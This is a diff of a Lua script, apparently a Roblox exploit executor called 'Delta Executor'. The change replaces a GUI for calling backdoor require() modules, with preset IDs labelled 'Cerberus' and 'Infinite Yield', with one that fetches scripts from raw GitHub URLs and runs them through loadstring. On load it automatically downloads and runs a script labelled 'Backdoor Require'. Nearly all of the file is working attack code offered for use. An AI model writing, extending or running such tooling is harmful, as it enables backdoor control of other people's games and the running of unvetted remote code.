@@ -1,21 +1,27 @@
--- Delta Executor - Server Sided Require GUI
--- Creates a window with textbox to execute require scripts
+-- Delta Executor - GitHub Require Executor
+-- Executes scripts from your GitHub repository
 
 local Players = game:GetService("Players")
-local TweenService = game:GetService("TweenService")
 local HttpService = game:GetService("HttpService")
 
--- Create ScreenGui
+-- Your GitHub raw links
+local SCRIPT_URLS = {
+    ["World Explorer"] = "https://raw.githubusercontent.com/ColdPersonVR/stuff-I-made-fixed/main/world-explorer.lua",
+    ["Backdoor Require"] = "https://raw.githubusercontent.com/ColdPersonVR/stuff-I-made-fixed/main/Backdoor-Require-Script-Executor",
+    ["Custom Script"] = "" -- Add your own link here
+}
+
+-- Create GUI
 local ScreenGui = Instance.new("ScreenGui")
-ScreenGui.Name = "RequireExecutor"
+ScreenGui.Name = "GitHubExecutor"
 ScreenGui.ResetOnSpawn = false
-ScreenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+ScreenGui.Parent = Players.LocalPlayer:WaitForChild("PlayerGui")
 
 -- Main Frame
 local MainFrame = Instance.new("Frame")
-MainFrame.Size = UDim2.new(0, 400, 0, 200)
-MainFrame.Position = UDim2.new(0.5, -200, 0.5, -100)
-MainFrame.BackgroundColor3 = Color3.fromRGB(30, 30, 30)
+MainFrame.Size = UDim2.new(0, 450, 0, 300)
+MainFrame.Position = UDim2.new(0.5, -225, 0.5, -150)
+MainFrame.BackgroundColor3 = Color3.fromRGB(25, 25, 25)
 MainFrame.BorderSizePixel = 0
 MainFrame.Active = true
 MainFrame.Draggable = true
@@ -23,17 +29,17 @@ MainFrame.Parent = ScreenGui
 
 -- Title Bar
 local TitleBar = Instance.new("Frame")
-TitleBar.Size = UDim2.new(1, 0, 0, 30)
-TitleBar.BackgroundColor3 = Color3.fromRGB(45, 45, 45)
+TitleBar.Size = UDim2.new(1, 0, 0, 35)
+TitleBar.BackgroundColor3 = Color3.fromRGB(40, 40, 40)
 TitleBar.BorderSizePixel = 0
 TitleBar.Parent = MainFrame
 
 local Title = Instance.new("TextLabel")
 Title.Size = UDim2.new(1, -30, 1, 0)
 Title.BackgroundTransparency = 1
-Title.Text = "Server Require Executor"
+Title.Text = "GitHub Script Executor"
 Title.TextColor3 = Color3.fromRGB(255, 255, 255)
-Title.TextSize = 14
+Title.TextSize = 16
 Title.Font = Enum.Font.GothamBold
 Title.TextXAlignment = Enum.TextXAlignment.Left
 Title.Parent = TitleBar
@@ -41,7 +47,7 @@ Title.Parent = TitleBar
 -- Close Button
 local CloseBtn = Instance.new("TextButton")
 CloseBtn.Size = UDim2.new(0, 25, 0, 25)
-CloseBtn.Position = UDim2.new(1, -28, 0, 2)
+CloseBtn.Position = UDim2.new(1, -30, 0, 5)
 CloseBtn.BackgroundColor3 = Color3.fromRGB(255, 50, 50)
 CloseBtn.Text = "X"
 CloseBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
@@ -49,35 +55,77 @@ CloseBtn.TextSize = 14
 CloseBtn.Font = Enum.Font.GothamBold
 CloseBtn.Parent = TitleBar
 
--- TextBox
-local TextBox = Instance.new("TextBox")
-TextBox.Size = UDim2.new(1, -20, 0, 35)
-TextBox.Position = UDim2.new(0, 10, 0, 40)
-TextBox.BackgroundColor3 = Color3.fromRGB(50, 50, 50)
-TextBox.BorderSizePixel = 0
-TextBox.Text = 'require(5151292433).Cerberus("YourName")'
-TextBox.PlaceholderText = "Enter require script here..."
-TextBox.TextColor3 = Color3.fromRGB(255, 255, 255)
-TextBox.TextSize = 13
-TextBox.Font = Enum.Font.Code
-TextBox.ClearTextOnFocus = true
-TextBox.Parent = MainFrame
+-- URL Input Section
+local UrlLabel = Instance.new("TextLabel")
+UrlLabel.Size = UDim2.new(1, -20, 0, 20)
+UrlLabel.Position = UDim2.new(0, 10, 0, 45)
+UrlLabel.BackgroundTransparency = 1
+UrlLabel.Text = "Script URL:"
+UrlLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+UrlLabel.TextSize = 12
+UrlLabel.Font = Enum.Font.Gotham
+UrlLabel.Parent = MainFrame
 
--- Run Button
-local RunBtn = Instance.new("TextButton")
-RunBtn.Size = UDim2.new(0, 150, 0, 35)
-RunBtn.Position = UDim2.new(0.5, -75, 0, 85)
-RunBtn.BackgroundColor3 = Color3.fromRGB(0, 170, 255)
-RunBtn.Text = "▶ Execute Server-Sided"
-RunBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
-RunBtn.TextSize = 14
-RunBtn.Font = Enum.Font.GothamBold
-RunBtn.Parent = MainFrame
+local UrlTextBox = Instance.new("TextBox")
+UrlTextBox.Size = UDim2.new(1, -20, 0, 30)
+UrlTextBox.Position = UDim2.new(0, 10, 0, 70)
+UrlTextBox.BackgroundColor3 = Color3.fromRGB(50, 50, 50)
+UrlTextBox.BorderSizePixel = 0
+UrlTextBox.Text = SCRIPT_URLS["Backdoor Require"]
+UrlTextBox.PlaceholderText = "Enter GitHub raw URL..."
+UrlTextBox.TextColor3 = Color3.fromRGB(255, 255, 255)
+UrlTextBox.TextSize = 12
+UrlTextBox.Font = Enum.Font.Code
+UrlTextBox.Parent = MainFrame
+
+-- Quick Script Buttons Label
+local QuickLabel = Instance.new("TextLabel")
+QuickLabel.Size = UDim2.new(1, -20, 0, 20)
+QuickLabel.Position = UDim2.new(0, 10, 0, 110)
+QuickLabel.BackgroundTransparency = 1
+QuickLabel.Text = "Quick Scripts:"
+QuickLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+QuickLabel.TextSize = 12
+QuickLabel.Font = Enum.Font.Gotham
+QuickLabel.Parent = MainFrame
+
+-- Create quick script buttons
+local yOffset = 135
+for name, url in pairs(SCRIPT_URLS) do
+    if url ~= "" then
+        local Btn = Instance.new("TextButton")
+        Btn.Size = UDim2.new(0, 130, 0, 25)
+        Btn.Position = UDim2.new(0, 10, 0, yOffset)
+        Btn.BackgroundColor3 = Color3.fromRGB(70, 70, 70)
+        Btn.Text = name
+        Btn.TextColor3 = Color3.fromRGB(255, 255, 255)
+        Btn.TextSize = 11
+        Btn.Font = Enum.Font.Gotham
+        Btn.Parent = MainFrame
+        
+        Btn.MouseButton1Click:Connect(function()
+            UrlTextBox.Text = url
+        end)
+        
+        yOffset = yOffset + 30
+    end
+end
+
+-- Execute Button
+local ExecuteBtn = Instance.new("TextButton")
+ExecuteBtn.Size = UDim2.new(0, 200, 0, 35)
+ExecuteBtn.Position = UDim2.new(0.5, -100, 0, 230)
+ExecuteBtn.BackgroundColor3 = Color3.fromRGB(0, 170, 255)
+ExecuteBtn.Text = "▶ Execute Script"
+ExecuteBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+ExecuteBtn.TextSize = 14
+ExecuteBtn.Font = Enum.Font.GothamBold
+ExecuteBtn.Parent = MainFrame
 
 -- Status Label
 local StatusLabel = Instance.new("TextLabel")
-StatusLabel.Size = UDim2.new(1, -20, 0, 25)
-StatusLabel.Position = UDim2.new(0, 10, 0, 130)
+StatusLabel.Size = UDim2.new(1, -20, 0, 20)
+StatusLabel.Position = UDim2.new(0, 10, 0, 275)
 StatusLabel.BackgroundTransparency = 1
 StatusLabel.Text = "Ready"
 StatusLabel.TextColor3 = Color3.fromRGB(0, 255, 100)
@@ -85,114 +133,62 @@ StatusLabel.TextSize = 12
 StatusLabel.Font = Enum.Font.Gotham
 StatusLabel.Parent = MainFrame
 
--- Output Box (for results)
-local OutputBox = Instance.new("TextBox")
-OutputBox.Size = UDim2.new(1, -20, 0, 30)
-OutputBox.Position = UDim2.new(0, 10, 0, 160)
-OutputBox.BackgroundColor3 = Color3.fromRGB(40, 40, 40)
-OutputBox.BorderSizePixel = 0
-OutputBox.Text = ""
-OutputBox.TextColor3 = Color3.fromRGB(255, 255, 150)
-OutputBox.TextSize = 11
-OutputBox.Font = Enum.Font.Code
-OutputBox.TextEditable = false
-OutputBox.Parent = MainFrame
-
--- Parent GUI to PlayerGui
-ScreenGui.Parent = Players.LocalPlayer:WaitForChild("PlayerGui")
-
--- Function to parse and execute require script
-local function ExecuteRequireScript(scriptText)
-    -- Extract script ID and arguments from text
-    local success, result = pcall(function()
-        -- Pattern match for require(scriptID).FunctionName("args")
-        local id, funcName, args = scriptText:match("require%((%d+)%)%.([%w_]+)%((.-)%)")
-        
-        if not id then
-            -- Try just require(scriptID)
-            id = scriptText:match("require%((%d+)%)")
-            if not id then
-                error("Invalid require format. Use: require(scriptID).FunctionName(args)")
-            end
-        end
-        
-        -- Parse arguments
-        local argTable = {}
-        if args and args ~= "" then
-            -- Split by commas and remove quotes
-            for arg in args:gmatch("[^,]+") do
-                arg = arg:gsub('^%s+', ''):gsub('%s+$', '')
-                -- Try to parse as number
-                local num = tonumber(arg)
-                if num then
-                    table.insert(argTable, num)
-                else
-                    -- Remove quotes if present
-                    arg = arg:gsub('^"', ''):gsub('"$', '')
-                    arg = arg:gsub("^'", ""):gsub("'$", "")
-                    table.insert(argTable, arg)
-                end
-            end
-        end
-        
-        -- Require the module
-        local module = require(tonumber(id))
-        
-        -- If function name specified, call that function
-        if funcName and module[funcName] then
-            return module[funcName](unpack(argTable))
-        elseif type(module) == "function" then
-            return module(unpack(argTable))
+-- Execute function
+local function ExecuteFromURL(url)
+    if url == "" then
+        return false, "No URL provided"
+    end
+    
+    StatusLabel.Text = "⏳ Fetching script..."
+    StatusLabel.TextColor3 = Color3.fromRGB(255, 255, 0)
+    
+    -- Fetch the script
+    local success, content = pcall(function()
+        return HttpService:GetAsync(url)
+    end)
+    
+    if not success then
+        return false, "Failed to fetch: " .. tostring(content)
+    end
+    
+    StatusLabel.Text = "⏳ Loading script..."
+    
+    -- Load and execute the script
+    local loadSuccess, loadResult = pcall(function()
+        local func = loadstring(content)
+        if func then
+            return func()
         else
-            -- Try common function names
-            for _, name in ipairs({"Main", "Init", "Run", "Execute", "Fire", "Start"}) do
-                if module[name] then
-                    return module[name](unpack(argTable))
-                end
-            end
-            return module
+            error("Failed to compile script")
         end
     end)
     
-    return success, result
+    if loadSuccess then
+        return true, "Script executed successfully!"
+    else
+        return false, "Execution error: " .. tostring(loadResult)
+    end
 end
 
--- Run button click handler
-RunBtn.MouseButton1Click:Connect(function()
-    local scriptText = TextBox.Text
-    if scriptText == "" then
-        StatusLabel.Text = "⚠ Please enter a script"
+-- Execute button click
+ExecuteBtn.MouseButton1Click:Connect(function()
+    local url = UrlTextBox.Text
+    
+    -- Validate URL
+    if not url:match("^https://") then
+        StatusLabel.Text = "⚠ Invalid URL format"
         StatusLabel.TextColor3 = Color3.fromRGB(255, 150, 0)
         return
     end
     
-    StatusLabel.Text = "⏳ Executing..."
-    StatusLabel.TextColor3 = Color3.fromRGB(255, 255, 0)
-    
-    -- Execute with small delay for visual feedback
-    task.wait(0.1)
-    
-    local success, result = ExecuteRequireScript(scriptText)
+    local success, result = ExecuteFromURL(url)
     
     if success then
-        StatusLabel.Text = "✓ Executed Successfully!"
+        StatusLabel.Text = "✓ " .. result
         StatusLabel.TextColor3 = Color3.fromRGB(0, 255, 100)
-        OutputBox.Text = "Result: " .. tostring(result)
-        
-        -- Broadcast to everyone (server-sided effect)
-        -- This makes it visible to all players
-        local RemoteEvent = Instance.new("RemoteEvent")
-        RemoteEvent.Name = "ServerRequire_" .. tostring(os.clock())
-        RemoteEvent.Parent = game:GetService("ReplicatedStorage")
-        RemoteEvent:FireServer("RequireExecuted", scriptText, tostring(result))
-        
-        -- Announce in chat
-        local Chat = game:GetService("Chat")
-        Chat:Chat(Players.LocalPlayer.Character, "Executed: " .. scriptText, Enum.ChatColor.Green)
     else
-        StatusLabel.Text = "✗ Execution Failed"
+        StatusLabel.Text = "✗ " .. result
         StatusLabel.TextColor3 = Color3.fromRGB(255, 50, 50)
-        OutputBox.Text = "Error: " .. tostring(result)
     end
 end)
 
@@ -201,27 +197,20 @@ CloseBtn.MouseButton1Click:Connect(function()
     ScreenGui:Destroy()
 end)
 
--- Preset buttons for quick execution
-local function CreatePresetButton(name, script, yPos)
-    local Btn = Instance.new("TextButton")
-    Btn.Size = UDim2.new(0, 120, 0, 25)
-    Btn.Position = UDim2.new(0, 10 + (yPos * 130), 0, 85)
-    Btn.BackgroundColor3 = Color3.fromRGB(70, 70, 70)
-    Btn.Text = name
-    Btn.TextColor3 = Color3.fromRGB(255, 255, 255)
-    Btn.TextSize = 11
-    Btn.Font = Enum.Font.Gotham
-    Btn.Parent = MainFrame
-    
-    Btn.MouseButton1Click:Connect(function()
-        TextBox.Text = script
-    end)
+-- Auto-execute your backdoor require script on load
+task.wait(1)
+print("=== GitHub Executor Loaded ===")
+print("Executing your Backdoor Require Script Executor...")
+
+-- Execute the backdoor script automatically
+local autoSuccess, autoResult = ExecuteFromURL(SCRIPT_URLS["Backdoor Require"])
+if autoSuccess then
+    StatusLabel.Text = "✓ Auto-executed backdoor script"
+    StatusLabel.TextColor3 = Color3.fromRGB(0, 255, 100)
+else
+    StatusLabel.Text = "✗ Auto-execute failed: " .. autoResult
+    StatusLabel.TextColor3 = Color3.fromRGB(255, 50, 50)
 end
 
--- Add preset buttons
-CreatePresetButton("Cerberus", 'require(5151292433).Cerberus("YourName")', 0)
-CreatePresetButton("Infinite Yield", 'require(10477612498).Load()', 1)
-
--- Initial print
-print("=== Server Require Executor Loaded ===")
-print("GUI created - Enter your require script and press Execute")
+-- Keep script running
+while wait(10) do end
